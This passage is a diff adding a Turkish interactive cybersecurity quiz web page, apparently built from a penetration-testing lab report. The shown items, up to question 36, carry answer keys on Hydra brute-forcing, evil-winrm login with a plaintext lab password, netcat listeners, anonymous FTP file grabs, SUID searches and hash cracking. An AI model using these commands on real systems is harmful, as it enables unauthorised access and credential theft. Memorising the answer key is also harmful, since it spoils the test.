@@ -1,0 +1,1129 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Siber Savunma — 250 Soruluk Etkileşimli Test</title>
+  <style>
+    :root {
+      --bg: #f4f6fa;
+      --surface: #ffffff;
+      --surface-alt: #f8fafc;
+      --border: #e2e8f0;
+      --border-strong: #cbd5e1;
+      --text: #0f172a;
+      --text-muted: #475569;
+      --text-soft: #64748b;
+      --accent: #2563eb;
+      --accent-hover: #1d4ed8;
+      --accent-soft: #eff6ff;
+      --green: #16a34a;
+      --green-bg: #dcfce7;
+      --green-border: #22c55e;
+      --green-text: #14532d;
+      --red: #dc2626;
+      --red-bg: #fee2e2;
+      --red-border: #ef4444;
+      --red-text: #7f1d1d;
+      --amber: #d97706;
+      --amber-bg: #fef3c7;
+      --amber-text: #78350f;
+      --shadow: 0 1px 3px rgba(15, 23, 42, 0.06), 0 4px 14px rgba(15, 23, 42, 0.04);
+      --radius: 14px;
+    }
+
+    body.dark {
+      --bg: #0b1120;
+      --surface: #131c31;
+      --surface-alt: #18233c;
+      --border: #253352;
+      --border-strong: #33456b;
+      --text: #f1f5f9;
+      --text-muted: #cbd5e1;
+      --text-soft: #94a3b8;
+      --accent: #3b82f6;
+      --accent-hover: #60a5fa;
+      --accent-soft: rgba(59, 130, 246, 0.16);
+      --green: #22c55e;
+      --green-bg: rgba(34, 197, 94, 0.18);
+      --green-border: #22c55e;
+      --green-text: #bbf7d0;
+      --red: #ef4444;
+      --red-bg: rgba(239, 68, 68, 0.18);
+      --red-border: #ef4444;
+      --red-text: #fecaca;
+      --amber: #f59e0b;
+      --amber-bg: rgba(245, 158, 11, 0.16);
+      --amber-text: #fde68a;
+      --shadow: 0 2px 10px rgba(0, 0, 0, 0.32);
+    }
+
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    html, body {
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      line-height: 1.55;
+      min-height: 100vh;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    button { font-family: inherit; cursor: pointer; }
+
+    .app-header {
+      position: sticky;
+      top: 0;
+      z-index: 30;
+      background: var(--surface);
+      border-bottom: 1px solid var(--border);
+      box-shadow: 0 1px 4px rgba(15, 23, 42, 0.04);
+    }
+
+    .header-inner {
+      max-width: 960px;
+      margin: 0 auto;
+      padding: 12px 16px 10px;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+
+    .header-top {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      flex-wrap: wrap;
+    }
+
+    .brand { display: flex; align-items: center; gap: 10px; min-width: 0; }
+
+    .brand-icon {
+      width: 34px;
+      height: 34px;
+      border-radius: 10px;
+      background: var(--accent-soft);
+      color: var(--accent);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+    }
+
+    .brand-title {
+      font-size: 16px;
+      font-weight: 700;
+      letter-spacing: -0.01em;
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    .brand-sub { font-size: 12px; color: var(--text-soft); }
+
+    .header-actions { display: flex; align-items: center; gap: 8px; flex-wrap: wrap; }
+
+    .btn {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      padding: 8px 13px;
+      font-size: 13px;
+      font-weight: 600;
+      border-radius: 10px;
+      border: 1px solid var(--border-strong);
+      background: var(--surface);
+      color: var(--text);
+      transition: background 0.15s ease, border-color 0.15s ease, transform 0.08s ease;
+    }
+
+    .btn:hover:not(:disabled) { background: var(--surface-alt); border-color: var(--text-soft); }
+    .btn:active:not(:disabled) { transform: scale(0.98); }
+    .btn:disabled { opacity: 0.45; cursor: not-allowed; }
+
+    .btn-primary { background: var(--accent); border-color: var(--accent); color: #ffffff; }
+    .btn-primary:hover:not(:disabled) { background: var(--accent-hover); border-color: var(--accent-hover); }
+
+    .btn-icon { padding: 8px; width: 34px; height: 34px; }
+
+    .mode-switch {
+      display: inline-flex;
+      background: var(--surface-alt);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 2px;
+    }
+
+    .mode-btn {
+      padding: 5px 10px;
+      font-size: 12px;
+      font-weight: 600;
+      border: none;
+      background: transparent;
+      color: var(--text-soft);
+      border-radius: 8px;
+      transition: background 0.15s ease, color 0.15s ease;
+    }
+
+    .mode-btn.active {
+      background: var(--surface);
+      color: var(--text);
+      box-shadow: 0 1px 2px rgba(15, 23, 42, 0.08);
+    }
+
+    .stats-bar {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      flex-wrap: wrap;
+      font-size: 12.5px;
+      font-weight: 600;
+    }
+
+    .stat-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 5px;
+      padding: 3px 10px;
+      border-radius: 999px;
+      background: var(--surface-alt);
+      border: 1px solid var(--border);
+      color: var(--text-muted);
+    }
+
+    .stat-pill.correct { background: var(--green-bg); border-color: transparent; color: var(--green-text); }
+    .stat-pill.wrong { background: var(--red-bg); border-color: transparent; color: var(--red-text); }
+
+    .progress-wrap { flex: 1; min-width: 120px; display: flex; align-items: center; gap: 8px; }
+    .progress-track { flex: 1; height: 8px; background: var(--border); border-radius: 999px; overflow: hidden; }
+    .progress-fill { height: 100%; width: 0%; background: var(--accent); border-radius: 999px; transition: width 0.25s ease; }
+    .progress-text { font-size: 12px; color: var(--text-soft); white-space: nowrap; min-width: 68px; text-align: right; }
+
+    .container { max-width: 960px; margin: 0 auto; padding: 20px 16px 60px; }
+
+    .palette-toggle-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 12px;
+      gap: 8px;
+      flex-wrap: wrap;
+    }
+
+    .hint-text { font-size: 12px; color: var(--text-soft); }
+
+    .palette-panel {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 14px;
+      margin-bottom: 16px;
+      box-shadow: var(--shadow);
+      max-height: 280px;
+      overflow-y: auto;
+    }
+
+    .palette-panel.hidden { display: none; }
+
+    .palette-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(40px, 1fr)); gap: 6px; }
+
+    .p-dot {
+      height: 32px;
+      border-radius: 8px;
+      border: 1px solid var(--border);
+      background: var(--surface-alt);
+      color: var(--text-muted);
+      font-size: 12px;
+      font-weight: 600;
+      transition: transform 0.08s ease, border-color 0.15s ease;
+    }
+
+    .p-dot:hover { border-color: var(--accent); }
+    .p-dot.current { outline: 2px solid var(--accent); outline-offset: 1px; color: var(--accent); font-weight: 700; }
+    .p-dot.correct { background: var(--green-bg); border-color: var(--green-border); color: var(--green-text); }
+    .p-dot.wrong { background: var(--red-bg); border-color: var(--red-border); color: var(--red-text); }
+
+    .question-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 22px;
+      box-shadow: var(--shadow);
+      margin-bottom: 18px;
+    }
+
+    .q-meta { display: flex; align-items: center; justify-content: space-between; gap: 8px; margin-bottom: 12px; }
+
+    .q-badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 12px;
+      font-weight: 700;
+      color: var(--accent);
+      background: var(--accent-soft);
+      padding: 4px 10px;
+      border-radius: 999px;
+    }
+
+    .q-orig { font-size: 11.5px; color: var(--text-soft); }
+
+    .q-text {
+      font-size: 16.5px;
+      font-weight: 600;
+      color: var(--text);
+      margin-bottom: 18px;
+      line-height: 1.58;
+      white-space: pre-wrap;
+      word-break: break-word;
+    }
+
+    .options-list { display: flex; flex-direction: column; gap: 10px; }
+
+    .option-btn {
+      width: 100%;
+      text-align: left;
+      display: flex;
+      align-items: flex-start;
+      gap: 12px;
+      padding: 13px 15px;
+      border-radius: 12px;
+      border: 1.5px solid var(--border);
+      background: var(--surface-alt);
+      color: var(--text);
+      font-size: 14.5px;
+      line-height: 1.48;
+      transition: background 0.15s ease, border-color 0.15s ease, color 0.15s ease, transform 0.08s ease;
+    }
+
+    .option-btn:hover:not(:disabled) { border-color: var(--accent); background: var(--accent-soft); }
+    .option-btn:active:not(:disabled) { transform: scale(0.995); }
+    .option-btn:disabled { cursor: default; }
+
+    .opt-letter {
+      width: 28px;
+      height: 28px;
+      border-radius: 8px;
+      border: 1px solid var(--border-strong);
+      background: var(--surface);
+      color: var(--text-muted);
+      font-size: 13px;
+      font-weight: 700;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+      margin-top: 1px;
+    }
+
+    .opt-label { flex: 1; padding-top: 3px; }
+
+    .opt-tag {
+      font-size: 11.5px;
+      font-weight: 700;
+      padding: 3px 8px;
+      border-radius: 999px;
+      white-space: nowrap;
+      align-self: center;
+      display: inline-flex;
+      align-items: center;
+      gap: 4px;
+      flex-shrink: 0;
+    }
+
+    .option-btn.is-correct { background: var(--green-bg); border-color: var(--green-border); color: var(--green-text); font-weight: 600; }
+    .option-btn.is-correct .opt-letter { background: var(--green); border-color: var(--green); color: #ffffff; }
+    .option-btn.is-correct .opt-tag { background: var(--green); color: #ffffff; }
+
+    .option-btn.is-wrong { background: var(--red-bg); border-color: var(--red-border); color: var(--red-text); font-weight: 600; }
+    .option-btn.is-wrong .opt-letter { background: var(--red); border-color: var(--red); color: #ffffff; }
+    .option-btn.is-wrong .opt-tag { background: var(--red); color: #ffffff; }
+
+    .option-btn.is-dimmed { opacity: 0.62; }
+
+    .feedback-box {
+      margin-top: 16px;
+      padding: 14px 16px;
+      border-radius: 12px;
+      border-left: 4px solid var(--green);
+      background: var(--surface-alt);
+      font-size: 14px;
+      line-height: 1.55;
+      color: var(--text-muted);
+      animation: fadeIn 0.2s ease;
+    }
+
+    .feedback-box.wrong { border-left-color: var(--red); }
+    .feedback-head { font-weight: 700; margin-bottom: 5px; display: flex; align-items: center; gap: 6px; }
+    .feedback-box.correct .feedback-head { color: var(--green); }
+    .feedback-box.wrong .feedback-head { color: var(--red); }
+    .feedback-correct-answer { margin-bottom: 6px; color: var(--text); font-weight: 600; font-size: 13.5px; }
+
+    .nav-row { display: flex; align-items: center; justify-content: space-between; gap: 10px; margin-top: 4px; }
+    .nav-row .btn { padding: 10px 18px; font-size: 14px; }
+
+    .summary-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 28px 22px;
+      text-align: center;
+      box-shadow: var(--shadow);
+      margin-bottom: 18px;
+    }
+
+    .summary-score { font-size: 46px; font-weight: 800; color: var(--accent); letter-spacing: -0.02em; line-height: 1.1; margin: 6px 0; }
+    .summary-title { font-size: 20px; font-weight: 700; margin-bottom: 4px; }
+    .summary-sub { color: var(--text-soft); font-size: 14px; margin-bottom: 18px; }
+
+    .summary-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; max-width: 440px; margin: 0 auto 22px; }
+    .summary-box { padding: 12px 8px; border-radius: 12px; background: var(--surface-alt); border: 1px solid var(--border); }
+    .summary-box .num { font-size: 22px; font-weight: 800; }
+    .summary-box .lbl { font-size: 12px; color: var(--text-soft); font-weight: 600; }
+    .summary-box.c .num { color: var(--green); }
+    .summary-box.w .num { color: var(--red); }
+
+    .summary-actions { display: flex; justify-content: center; gap: 10px; flex-wrap: wrap; }
+
+    .toast {
+      position: fixed;
+      bottom: 20px;
+      left: 50%;
+      transform: translateX(-50%) translateY(20px);
+      background: var(--text);
+      color: var(--surface);
+      padding: 9px 16px;
+      border-radius: 999px;
+      font-size: 13px;
+      font-weight: 600;
+      opacity: 0;
+      pointer-events: none;
+      transition: opacity 0.2s ease, transform 0.2s ease;
+      z-index: 60;
+      box-shadow: 0 6px 20px rgba(0, 0, 0, 0.2);
+    }
+
+    .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(4px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    @media (max-width: 600px) {
+      .question-card { padding: 16px; }
+      .q-text { font-size: 15.5px; }
+      .option-btn { padding: 11px 12px; font-size: 14px; }
+      .brand-title { font-size: 15px; }
+      .opt-tag { display: none; }
+    }
+  </style>
+</head>
+<body>
+  <header class="app-header">
+    <div class="header-inner">
+      <div class="header-top">
+        <div class="brand">
+          <div class="brand-icon" aria-hidden="true">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
+              <path d="m9 12 2 2 4-4"/>
+            </svg>
+          </div>
+          <div>
+            <div class="brand-title">Siber Savunma Testi</div>
+            <div class="brand-sub" id="modeSubtitle">250 soru • Her yeniden çözümde sorular ve şıklar karışır</div>
+          </div>
+        </div>
+        <div class="header-actions">
+          <div class="mode-switch" role="group" aria-label="Görünüm modu">
+            <button type="button" class="mode-btn active" id="btnModeSingle">Tek Tek</button>
+            <button type="button" class="mode-btn" id="btnModeList">Tümü</button>
+          </div>
+          <button type="button" class="btn btn-primary" id="btnRestart" title="Soruların ve şıkların yerini karıştırarak baştan başla">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M21 12a9 9 0 1 1-9-9c2.52 0 4.93 1 6.74 2.74L21 8"/>
+              <path d="M21 3v5h-5"/>
+            </svg>
+            Yeniden Çöz
+          </button>
+          <button type="button" class="btn btn-icon" id="btnTheme" title="Koyu / Açık tema" aria-label="Tema değiştir">
+            <svg id="iconSun" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="display:none">
+              <circle cx="12" cy="12" r="4"/>
+              <path d="M12 2v2M12 20v2m-7.07-14.07 1.41 1.41m11.32 11.32 1.41 1.41M2 12h2m16 0h2m-14.07 7.07 1.41-1.41M17.66 6.34l1.41-1.41"/>
+            </svg>
+            <svg id="iconMoon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"/>
+            </svg>
+          </button>
+        </div>
+      </div>
+
+      <div class="stats-bar">
+        <span class="stat-pill correct" id="statCorrect">Doğru: 0</span>
+        <span class="stat-pill wrong" id="statWrong">Yanlış: 0</span>
+        <span class="stat-pill" id="statLeft">Kalan: 250</span>
+        <button type="button" class="btn" id="btnRetryWrong" style="display:none; padding: 3px 10px; font-size: 12px; border-radius: 999px;">
+          Yanlışları Çöz
+        </button>
+        <div class="progress-wrap">
+          <div class="progress-track">
+            <div class="progress-fill" id="progressFill"></div>
+          </div>
+          <div class="progress-text" id="progressText">0 / 250</div>
+        </div>
+      </div>
+    </div>
+  </header>
+
+  <main class="container" id="mainContainer"></main>
+
+  <div class="toast" id="toast" role="status" aria-live="polite"></div>
+
+  <script>
+    const RAW_QUESTIONS = [
+      { id: 1, question: "Ağ keşfi ve pentest çalışmalarında SSH, FTP ve SMB servislerinin varsayılan olarak kullandığı temel TCP portları aşağıdakilerden hangisinde doğru verilmiştir?", options: ["SSH: 53, FTP: 22, SMB: 21", "SSH: 25, FTP: 110, SMB: 143", "SSH: 22, FTP: 21, SMB: 445 (ve 139)", "SSH: 80, FTP: 443, SMB: 53", "SSH: 3389, FTP: 69, SMB: 123"], correctIndex: 2, explanation: "SSH 22, FTP 21, SMB ise modern sistemlerde 445 (ve NetBIOS üzerinden 139) numaralı TCP portlarını kullanır." },
+      { id: 2, question: "Kali Linux terminalinde 'ftp 192.168.80.130' komutu çalıştırıldığında ve kullanıcı adı olarak 'anonymous' girildiğinde, anonim giriş açıksa beklenen çıktı aşağıdakilerden hangisidir?", options: ["Permission denied on /etc/shadow", "Connection timed out on port 443", "230 Login successful.", "Kernel panic - not syncing", "404 Not Found"], correctIndex: 2, explanation: "FTP protokolünde başarılı oturum açma yanıt kodu 230'dur." },
+      { id: 3, question: "Bağlı bulunulan yerel ağdaki aktif cihazların IP ve MAC adreslerini Katman 2 ARP paketleri göndererek otomatik keşfetmek için kullanılan komut hangisidir?", options: ["grep \"Failed password\" /var/log/auth.log", "free -m", "chmod 600 ~/.ssh/id_rsa", "sudo arp-scan -l", "ufw status"], correctIndex: 3, explanation: "sudo arp-scan -l komutu yerel alt ağda ARP istekleri göndererek canlı cihazların IP ve MAC adreslerini listeler." },
+      { id: 4, question: "FTP servisinde 'anonymous' kullanıcı adıyla parolasız giriş yapılabilmesi güvenlik açısından nasıl değerlendirilir ve nasıl önlenir?", options: ["Yetkisiz kişilerin dosya okuyup yazabilmesine yol açabilecek bir açıklıktır; anonim erişim kapatılmalıdır", "Güvenli şifreleme protokolüdür; tüm sunucularda açık bırakılmalıdır", "SSH anahtarlarını güvenli şekilde dağıtır", "Yalnızca sistem saatini eşitlemeye yarar; güvenlik etkisi yoktur", "Güvenlik duvarını otomatik olarak yapılandırır"], correctIndex: 0, explanation: "Anonim FTP erişimi yetkisiz veri okuma/yazma riski oluşturur; gereksizse kapatılmalıdır." },
+      { id: 5, question: "'nmap -sV -p 22 192.168.80.130' komutunun çıktısında '22/tcp open ssh OpenSSH 8.9p1' satırının çıkması neyi ifade eder?", options: ["Hedef sistemin 22 numaralı TCP portunda SSH servisinin açık olduğunu ve çalışan yazılım sürüm bilgisinin göründüğünü", "SMB paylaşım klasörlerinin silindiğini", "Yerel ağdaki tüm ARP tablolarının temizlendiğini", "Sistem saatinin sıfırlandığını", "Hedef makinenin ağ bağlantısının tamamen koptuğunu"], correctIndex: 0, explanation: "-sV parametresi servis ve sürüm tespiti yapar; 22/tcp üzerinde OpenSSH 8.9p1 çalıştığını gösterir." },
+      { id: 6, question: "Hedef makinedeki açık TCP portlarını bulmak ve bu portlarda çalışan servislerin sürüm bilgisini öğrenmek için kullanılan Nmap komutu hangisidir?", options: ["nmap -sV 192.168.80.130", "rm -rf /tmp/*", "lsblk", "uptime", "passwd root"], correctIndex: 0, explanation: "nmap -sV komutu açık portları ve bu portlardaki servislerin sürüm bilgilerini tespit eder." },
+      { id: 7, question: "Kali Linux'ta 'ftp 192.168.80.130' ile bağlanıp kullanıcı adı olarak 'anonymous' girildiğinde '230 Login successful.' çıktısı alınıyorsa bu durum neyi gösterir?", options: ["Güvenlik duvarının 21 numaralı portu engellediğini", "FTP sunucusunda anonim oturum açmanın açık olduğunu ve kimlik doğrulaması olmadan erişim sağlandığını", "Sunucudaki RAM belleğin tamamen dolduğunu", "Hedef sunucunun tüm gelen bağlantıları reddettiğini", "SSH anahtar doğrulamasının zorunlu tutulduğunu"], correctIndex: 1, explanation: "230 yanıtı anonim girişin etkin olduğunu ve kimlik doğrulaması olmadan erişim sağlandığını doğrular." },
+      { id: 8, question: "Hazırlanan kullanıcı adı ('users') ve parola ('password') listeleriyle FTP servisine Hydra üzerinden kaba kuvvet saldırısı başlatmak için kullanılan komut hangisidir?", options: ["history -c", "cat /etc/shells", "env", "ping -c 1 127.0.0.1", "hydra -L users -P password 192.168.80.144 ftp -vV"], correctIndex: 4, explanation: "Hydra'da -L kullanıcı listesini, -P parola listesini, ftp ise hedef protokolü belirtir." },
+      { id: 9, question: "Kali Linux'ta 'nmap -p 21,22,139,445 192.168.80.130' komutu çalıştırıldığında, FTP ve SMB portları açıksa çıktıda aşağıdakilerden hangisinin görülmesi beklenir?", options: ["User root added to sudoers", "Disk /dev/sda1 unmounted", "0 bytes copied, 0.001 s", "Swap memory disabled", "21/tcp open ftp ve 445/tcp open microsoft-ds"], correctIndex: 4, explanation: "Nmap çıktısında açık olan FTP portu 21/tcp open ftp, SMB portu 445/tcp open microsoft-ds olarak görünür." },
+      { id: 10, question: "FTP oturumunda pasif modu kapatıp sunucudaki '.env' ve 'DVRParams.ini' dosyalarını yerel makineye indirmek için sırasıyla hangi komutlar kullanılır?", options: ["ifconfig down, route del, halt", "passive, ls, get .env ve get DVRParams.ini", "useradd, passwd, su", "chmod 777, rm -rf, reboot", "tar -xf, gcc, make"], correctIndex: 1, explanation: "FTP istemcisinde passive modu değiştirir, ls dosyaları listeler, get komutu ise dosyayı indirir." },
+      { id: 11, question: "Kali Linux'ta kurulu paketlerdeki bilinen güvenlik zafiyetlerini kapatmak için paket listelerini güncelleyip sistem yükseltmesi yapan standart komut ikilisi hangisidir?", options: ["ip route flush cache", "uname -a && uptime", "apt update && apt upgrade -y", "lsmod | grep usb", "apt remove openssh-server"], correctIndex: 2, explanation: "apt update paket listelerini yeniler, apt upgrade -y kurulu paketleri güncel sürümlere yükseltir." },
+      { id: 12, question: "'50130.py' betiğine ilgili parola hash değeri girildikten sonra scripti çalıştırıp parolayı çözmek için hangi komut kullanılır?", options: ["chmod +x /etc/shadow", "python3 50130.py", "ftp 192.168.80.144", "ls -la /root", "bash 50130.py"], correctIndex: 1, explanation: ".py uzantılı Python betikleri python3 yorumlayıcısı ile çalıştırılır." },
+      { id: 13, question: "Elde edilen 'Sandra' kullanıcı adı ve çözümlenen parola ile hedef sistemin açık 5985 (WinRM) portu üzerinden uzaktan PowerShell oturumu açmak için kullanılan komut hangisidir?", options: ["ssh root@192.168.80.144", "smbclient -L //192.168.80.144 -N", "evil-winrm -i 192.168.80.144 -u Sandra -p \"R0h4nK413s1\"", "arp-scan -l", "ufw status"], correctIndex: 2, explanation: "evil-winrm aracı 5985 (HTTP) / 5986 (HTTPS) WinRM portları üzerinden Windows'ta uzak PowerShell oturumu açar." },
+      { id: 14, question: "Oturumdaki kullanıcı kimliğini ve etkin özel ayrıcalıkları (örneğin SeImpersonatePrivilege veya SeManageVolumePrivilege durumunu) görüntülemek için raporda kullanılan komutlar hangileridir?", options: ["whoami ve whoami /priv", "mkdir test ve touch dosya.txt", "lsblk ve cal", "exit ve env", "uname -r ve uptime"], correctIndex: 0, explanation: "whoami aktif kullanıcıyı, whoami /priv ise kullanıcıya atanmış Windows ayrıcalıklarını listeler." },
+      { id: 15, question: "Çalıştırıldığında '22/tcp open ssh OpenSSH 8.9p1' benzeri port ve servis sürüm çıktısı veren komut hangisi olmalıdır?", options: ["env", "lsblk", "free -m", "nmap -sV -p 22 192.168.80.130", "hostname"], correctIndex: 3, explanation: "Nmap'te -sV servis sürümünü, -p 22 ise yalnızca 22. portu taramayı sağlar." },
+      { id: 16, question: "Bir ağ taraması sonucunda hedefte yalnızca 22/tcp (ssh) portunun açık görülmesi neyi ifade eder?", options: ["Sistemde dışarıdan erişilebilir servis olarak yalnızca SSH portunun yanıt verdiğini", "Ağ kablosunun takılı olmadığını", "Sistemin tamamen kapalı olduğunu", "SMB ve FTP servislerinin şifreli olarak çalıştığını", "Hedef makinedeki tüm portların güvenlik zafiyeti barındırdığını"], correctIndex: 0, explanation: "Yalnızca 22/tcp açık görünüyorsa dışarıdan yanıt veren tek taranan servis SSH'tır." },
+      { id: 17, question: "Kali tarafında 4444 veya 5555 portlarında gelen bağlantıları dinlemek için raporda kullanılan netcat komutu hangisidir?", options: ["lsblk", "uptime", "nc -lvnp 4444 (veya nc -lvnp 5555)", "mkdir klasor", "touch not.txt"], correctIndex: 2, explanation: "Netcat'te -l dinleme, -v ayrıntılı çıktı, -n DNS çözümlememe, -p port belirtme parametreleridir." },
+      { id: 18, question: "Kali Linux'ta hedef bir makineden SMB paylaşımlarındaki dosyaları indirmek veya listelemek için etkileşimli bir SMB oturumu açmaya yarayan komut aşağıdakilerden hangisidir?", options: ["uname -a", "free -h", "date", "smbclient //192.168.80.130/paylasim -N", "cat /etc/passwd"], correctIndex: 3, explanation: "smbclient aracı SMB paylaşımlarına bağlanıp dosya listeleme ve indirme işlemleri için kullanılır." },
+      { id: 19, question: "Özel SSH anahtar dosyasının yalnızca dosya sahibi tarafından okunup yazılabilmesini sağlayarak yetkisiz erişimi engellemek için kullanılan komut hangisidir?", options: ["mv ~/.ssh/id_rsa /tmp", "rm ~/.ssh/id_rsa", "chmod 777 ~/.ssh/id_rsa", "cat /etc/passwd", "chmod 600 ~/.ssh/id_rsa"], correctIndex: 4, explanation: "600 izni yalnızca dosya sahibine okuma ve yazma (rw-------) yetkisi verir." },
+      { id: 20, question: "Kurumsal savunma mimarisinde güvenlik duvarları, sunucular, IDS/IPS cihazları ve uç noktalardan gelen günlük (log) kayıtlarını merkezi olarak toplayıp korelasyon kurallarıyla olay tespiti yapan sistem hangisidir?", options: ["BGP (Sınır Ağ Geçidi Protokolü)", "SMTP (Basit Posta Aktarım Protokolü)", "DHCP (Dinamik Ana Bilgisayar Yapılandırma Protokolü)", "SIEM (Güvenlik Bilgileri ve Olay Yönetimi)", "SNMP (Basit Ağ Yönetim Protokolü)"], correctIndex: 3, explanation: "SIEM, farklı kaynaklardan log toplayıp korelasyonla güvenlik olaylarını tespit eden merkezi platformdur." },
+      { id: 21, question: "HTTP servisi varsayılan olarak hangi TCP portunu kullanır?", options: ["80", "110", "25", "3389", "21"], correctIndex: 0, explanation: "Şifresiz HTTP web trafiği varsayılan olarak TCP 80 portunu kullanır." },
+      { id: 22, question: "HTTPS servisi varsayılan olarak hangi TCP portunu kullanır?", options: ["443", "21", "53", "23", "80"], correctIndex: 0, explanation: "TLS/SSL ile korunan HTTPS trafiği varsayılan olarak TCP 443 portunu kullanır." },
+      { id: 23, question: "RDP (Uzak Masaüstü) servisi varsayılan olarak hangi portu kullanır?", options: ["25", "22", "21", "445", "3389"], correctIndex: 4, explanation: "Windows Uzak Masaüstü Protokolü (RDP) varsayılan olarak TCP 3389 portunu kullanır." },
+      { id: 24, question: "Bir hedefte 1'den 65535'e kadar tüm portları taramak için kullanılan Nmap komutu hangisidir?", options: ["nmap -F 192.168.1.10", "nmap --top-ports 10 192.168.1.10", "nmap -sL 192.168.1.10", "nmap -sn 192.168.1.10", "nmap -p- 192.168.1.10"], correctIndex: 4, explanation: "-p- parametresi 1'den 65535'e kadar tüm TCP portlarını taramayı sağlar." },
+      { id: 25, question: "Nmap ile açık portlarda çalışan servislerin sürümünü öğrenmek için hangi parametre kullanılır?", options: ["-O", "-sV", "-e", "-6", "-sn"], correctIndex: 1, explanation: "-sV servis ve sürüm tespiti parametresidir (-O işletim sistemi tespiti yapar)." },
+      { id: 26, question: "Nmap ile UDP portlarını taramak için hangi parametre kullanılır?", options: ["-sW", "-sM", "-sT", "-sA", "-sU"], correctIndex: 4, explanation: "Nmap'te UDP port taraması için -sU parametresi kullanılır." },
+      { id: 27, question: "DHCP servisi ne işe yarar?", options: ["Saati senkronize eder", "Dosya paylaşımı yapar", "Ağdaki cihazlara otomatik IP adresi dağıtır", "Web sayfası sunar", "E-posta gönderir"], correctIndex: 2, explanation: "DHCP istemcilere otomatik IP, subnet mask, gateway ve DNS bilgilerini dağıtır." },
+      { id: 28, question: "SMB servisi Windows ağlarında temel olarak ne işe yarar?", options: ["Yalnızca e-posta gönderir", "Yalnızca saat senkronize eder", "Dosya ve yazıcı paylaşımı sağlar", "Yalnızca VPN kurar", "Yalnızca DNS çözümler"], correctIndex: 2, explanation: "SMB (Server Message Block) ağ üzerinde dosya, klasör ve yazıcı paylaşımı sağlar." },
+      { id: 29, question: "FTP servisine karşı kullanıcı adı/parola sözlük (brute force) saldırısı için en çok kullanılan araç hangisidir?", options: ["Snort", "BloodHound", "Wireshark", "Hydra", "Mimikatz"], correctIndex: 3, explanation: "Hydra, FTP, SSH, HTTP vb. ağ servislerine karşı hızlı kaba kuvvet/sözlük saldırısı aracıdır." },
+      { id: 30, question: "SSH servisi varsayılan olarak hangi TCP portunu kullanır?", options: ["22", "80", "21", "443", "23"], correctIndex: 0, explanation: "SSH (Secure Shell) varsayılan olarak TCP 22 portunu kullanır." },
+      { id: 31, question: "Telnet servisi varsayılan olarak hangi TCP portunu kullanır?", options: ["80", "25", "23", "22", "21"], correctIndex: 2, explanation: "Şifresiz uzaktan erişim protokolü Telnet varsayılan olarak TCP 23 portunu kullanır." },
+      { id: 32, question: "John the Ripper ile bir hash'i rockyou.txt sözlüğüyle kırmak için hangi parametre kullanılır?", options: ["--list", "--test", "--incremental", "--show", "--wordlist=rockyou.txt"], correctIndex: 4, explanation: "Sözlük dosyası belirtmek için --wordlist=<dosya> parametresi kullanılır." },
+      { id: 33, question: "Hashcat ile NTLM hash'lerini kırmak için kullanılan mod numarası hangisidir?", options: ["-m 1000", "-m 3200", "-m 1800", "-m 500", "-m 0"], correctIndex: 0, explanation: "Hashcat'te NTLM hash türü -m 1000 mod numarasıyla belirtilir." },
+      { id: 34, question: "Hashcat ile düz MD5 hash'lerini kırmak için kullanılan mod numarası hangisidir?", options: ["-m 1000", "-m 2500", "-m 1700", "-m 900", "-m 0"], correctIndex: 4, explanation: "Hashcat'te düz MD5 için mod numarası -m 0'dır." },
+      { id: 35, question: "Linux'ta SUID biti set edilmiş dosyaları bulmak için kullanılan komut hangisidir?", options: ["find / -name '*.suid'", "cat /etc/passwd", "ls -la /root", "chmod -R 755 /", "find / -perm -4000 2>/dev/null"], correctIndex: 4, explanation: "4000 izni SUID bitini temsil eder; 2>/dev/null hata mesajlarını gizler." },
+      { id: 36, question: "Mevcut kullanıcının sudo ile çalıştırabileceği komutları görmek için hangi komut kullanılır?", options: ["su -", "sudo -l", "whoami", "id -u", "sudo -k"], correctIndex: 1, explanation: "sudo -l (list), mevcut kullanıcının sudo yetkilerini ve izin verilen komutları listeler." },
